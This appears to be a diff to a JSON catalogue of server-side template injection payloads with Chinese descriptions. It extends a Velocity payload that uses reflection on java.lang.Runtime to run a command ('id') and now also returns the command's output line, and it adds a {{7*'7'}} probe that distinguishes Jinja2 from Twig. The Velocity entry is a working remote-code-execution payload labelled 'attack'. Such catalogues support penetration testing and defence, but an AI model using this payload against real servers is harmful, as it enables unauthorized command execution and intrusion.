@@ -129,8 +129,8 @@
       "id": "ssti-velocity",
       "title": "Velocity 执行",
       "category": "Java 系",
-      "code": "#set($x='')#set($rt=$x.class.forName('java.lang.Runtime').getRuntime())#set($p=$rt.exec('id'))#set($br=$p.getInputStream())",
-      "desc": "通过反射获取 Runtime 执行命令，适用于 Velocity 模板注入。",
+      "code": "#set($x='')#set($rt=$x.class.forName('java.lang.Runtime').getRuntime())#set($p=$rt.exec('id'))#set($br=$p.getInputStream())#set($buf=new java.io.BufferedReader(new java.io.InputStreamReader($br)))#set($line=$buf.readLine())$line",
+      "desc": "通过反射获取 Runtime 执行命令，并读取返回流的第一行；适合 id、whoami 等单行输出。",
       "tags": ["ssti", "velocity", "java", "rce"],
       "vars": [],
       "risk": "attack",
@@ -258,6 +258,22 @@
       "vars": [],
       "risk": "attack",
       "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssti-detect-quote",
+      "title": "字符串乘法指纹",
+      "category": "探测与识别",
+      "code": "{{7*'7'}}",
+      "desc": "Jinja2 返回 7777777（字符串重复），Twig 返回 49（数值相乘），可快速区分 Python 与 PHP 模板引擎。",
+      "tags": [
+        "ssti",
+        "detect",
+        "jinja2",
+        "twig"
+      ],
+      "vars": [],
+      "risk": "safe",
+      "source": "公开资料"
     }
   ]
 }
